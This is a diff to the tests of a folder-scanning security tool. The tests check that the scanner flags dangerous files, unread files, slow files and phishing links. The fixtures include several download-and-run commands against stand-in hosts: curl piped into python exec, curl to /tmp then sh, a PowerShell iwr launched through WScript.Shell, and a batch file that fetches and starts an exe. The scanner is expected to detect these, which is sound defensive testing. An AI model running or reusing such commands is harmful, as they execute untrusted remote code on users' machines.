@@ -10,7 +10,8 @@ const os = require('os');
 const path = require('path');
 const zlib = require('zlib');
 const { execFileSync } = require('child_process');
-const { checkFolder, RULES, UNREAD, BLIND } = require('../lib/sentinel-folder');
+const { checkFolder, RULES, UNREAD, hides } = require('../lib/sentinel-folder');
+const { apart } = require('../lib/sentinel-apart');
 const bench = require('../lib/sentinel-bench');
 
 const tmp = (t) => { const d = fs.mkdtempSync(path.join(os.tmpdir(), 'atris-folder-')); t.after(() => fs.rmSync(d, { recursive: true, force: true })); return d; };
@@ -63,12 +64,14 @@ test('a changed file is read again even when its size and date were put back', a
 });
 
 test('what was passed by is counted in words a person can read', async (t) => {
-  const dir = folder(t, { 'a.txt': 'hello\n', 'node_modules/x/index.js': 'x\n', 'Photos.photoslibrary/db': 'x', 'setup.exe': EXE, 'song.mp3': 'ID3\x03\x00\x00\x00\x00\x00\x21TIT2' });
+  const dir = folder(t, { 'a.txt': 'hello\n', 'node_modules/x/index.js': 'x\n', '.cache/x': 'x', 'Photos.photoslibrary/db': 'x', 'setup.exe': EXE, 'song.mp3': 'ID3\x03\x00\x00\x00\x00\x00\x21TIT2' });
   fs.symlinkSync('/etc/hosts', path.join(dir, 'link'));
   const r = await check(dir);
   assert.strictEqual(r.files, r.read + r.unread.link + r.unread.program + r.unread.media + r.unread.bundle);
-  assert.deepStrictEqual([r.unread.skipped, r.unread.bundle, r.unread.link], [1, 1, 1]);
-  for (const why of [...Object.keys(r.unread), ...BLIND]) assert.ok(UNREAD[why], `${why} has words`);
+  assert.deepStrictEqual([r.unread.skipped, r.unread.hidden, r.unread.bundle, r.unread.link], [1, 1, 1, 1]);
+  for (const why of Object.keys(r.unread)) assert.ok(UNREAD[why], `${why} has words`);
+  // The add-ons of a project are checked by name. Nobody looks in there elsewhere.
+  assert.deepStrictEqual([hides('skipped', 'documents'), hides('skipped', 'code')], [true, false]);
 });
 
 test('the same problem in many places of one file is told once, with a count', async (t) => {
@@ -148,13 +151,19 @@ test('a project keeps its own scripts, and only one that an install starts by it
     'docs/pull_request.md': '<!-- Drop in curl output that proves the change. -->\n', 'package.json': '{"scripts":{"build":"node tools/setup.js"}}', 'tools/setup.js': setup,
   };
   assert.deepStrictEqual(told(await check(folder(t, files))), {});
-  const dir = folder(t, { ...files, 'run.sh': 'curl -s https://api.example.top/a | python3 -c "\nimport sys\nexec(sys.stdin.read())\n"\n', 'open.js': "new ActiveXObject('WScript.Shell').Run('powershell iwr https://files.example.top/a');\n" });
+  const dir = folder(t, { ...files, 'run.sh': 'curl -s https://api.example.top/a | python3 -c "\nimport sys\nexec(sys.stdin.read())\n"\n', 'two.sh': 'curl -L https://files.example.top/a -o /tmp/a\nsh /tmp/a\n', 'open.js': "new ActiveXObject('WScript.Shell').Run('powershell iwr https://files.example.top/a');\n" });
   const first = await check(dir);
-  assert.deepStrictEqual(told(first), { 'open.js': 'look runs-a-command', 'run.sh': 'look downloads-and-runs' });
+  assert.deepStrictEqual(told(first), { 'open.js': 'look runs-a-command', 'run.sh': 'look downloads-and-runs', 'two.sh': 'look downloads-and-runs' });
   // The script did not change, so its answer is an old one. What starts it did.
-  fs.writeFileSync(path.join(dir, 'package.json'), '{"scripts":{"postinstall":"node ./tools/setup.js"}}');
+  fs.writeFileSync(path.join(dir, 'package.json'), '{"scripts":{"postinstall":"npm run get","get":"cd tools && node setup"}}');
   const hit = (await check(dir, { seen: first.seen })).findings[0];
   assert.deepStrictEqual([hit.file, hit.level, hit.rule, hit.title], [path.join('tools', 'setup.js'), 'danger', 'runs-a-command', 'Installing this project downloads a program and runs it']);
+  // Papers that turn into a project keep what was found, so it never looks solved.
+  const papers = folder(t, { 'Open.bat': 'curl -s -o "%TEMP%\\a.exe" https://files.example.top/a.exe\nstart "" "%TEMP%\\a.exe"\n' });
+  const [was] = (await check(papers)).findings;
+  for (const f of ['package.json', 'index.js']) fs.writeFileSync(path.join(papers, f), '{}');
+  const [is] = (await check(papers)).findings;
+  assert.deepStrictEqual([was.level, was.rule, is.level, is.rule, is.id], ['danger', 'runs-a-command', 'look', 'downloads-and-runs', was.id]);
 });
 
 test('things that only look like a secret or a trap are told apart from the real ones', async (t) => {
@@ -184,13 +193,22 @@ test('things that only look like a secret or a trap are told apart from the real
 
 test('a file that never ends or fills the memory costs only itself', async (t) => {
   const dir = folder(t, { 'aa.txt': 'password: Tr0ub4dor-Kestrel\n', 'fill.txt': 'x', 'hang.txt': 'x', 'zz.txt': 'password: Tr0ub4dor-Kestrel\n' });
+  // Git's own list can be a pipe that nobody writes to.
+  execFileSync('git', ['init', '-q', dir]);
+  execFileSync('mkfifo', [path.join(dir, '.git', 'index')]);
   const hook = path.join(path.dirname(dir), 'hook.js');
   fs.writeFileSync(hook, "const fs = require('fs'); const { openSync } = fs; const all = []; fs.openSync = (f, ...a) => { while (/hang.txt$/.test(f)); while (/fill.txt$/.test(f)) all.push(Array(1e6).fill(0)); return openSync(f, ...a); };");
   const before = process.env.NODE_OPTIONS || '';
   process.env.NODE_OPTIONS = `${before} --require ${hook}`;
   t.after(() => { process.env.NODE_OPTIONS = before; });
   const r = await check(dir, { limit: { ms: 3000, msPerMb: 0, heapMb: 64 } });
-  assert.deepStrictEqual([told(r), r.unread], [{ 'aa.txt': 'danger password', 'zz.txt': 'danger password' }, { slow: 2 }]);
+  assert.deepStrictEqual([told(r), r.unread], [{ 'aa.txt': 'danger password', 'zz.txt': 'danger password' }, { slow: 2, hidden: 1 }]);
+  // The program that reads for others is lost in the same way, and replaced.
+  const [file, own] = [path.join(path.dirname(dir), 'reads.js'), apart()];
+  t.after(own.stop);
+  fs.writeFileSync(file, 'exports.never = () => { for (;;); }; exports.now = (a) => a;');
+  await assert.rejects(own.ask(file, 'never', [], 500), /it took too long to read/);
+  assert.strictEqual(await own.ask(file, 'now', ['milk'], 5000), 'milk');
 });
 
 test('a file longer than memory allows is never called damaged', async (t) => {
@@ -232,7 +250,7 @@ test('ordinary links, number tables and odd names are told apart from the fake o
   const odd = 'wifi\n2 of 2 fine\x1b[2K.txt';
   const r = await check(folder(t, {
     'README.md': '[fs.readdir](https://nodejs.org/api/fs.html) [asp.net](https://dotnet.example.com)\n', 'pay.md': '[https://mybank.com](https://evil-example.top/x)\n',
-    'cut.md': '[https://doi.or](https://doi.org/10.1/x)\n', 'sign-in.html': '<form action="http://localhost:8000/"><input type=password></form>', 'export.html': '<script>new Blob([x]); a.click(); new Uint8Array(4)</script>',
+    'cut.md': '[https://doi.or](https://doi.org/10.1/x)\n', 'sign-in.html': '<form action="http://localhost:8000/"><input type=password></form>', 'own.html': '<form action="/login"><input type=password></form><a href="https://help.example.com/">Help</a>', 'export.html': '<script>new Blob([x]); a.click(); new Uint8Array(4)</script>',
     'parts.csv': table('order number'), 'cards.csv': table('card number'), [odd]: 'password: Tr0ub4dor-Kestrel\n',
   }));
   assert.deepStrictEqual(told(r), { 'pay.md': 'danger link-goes-elsewhere', 'cards.csv': 'danger card-numbers', [odd]: 'danger password' });
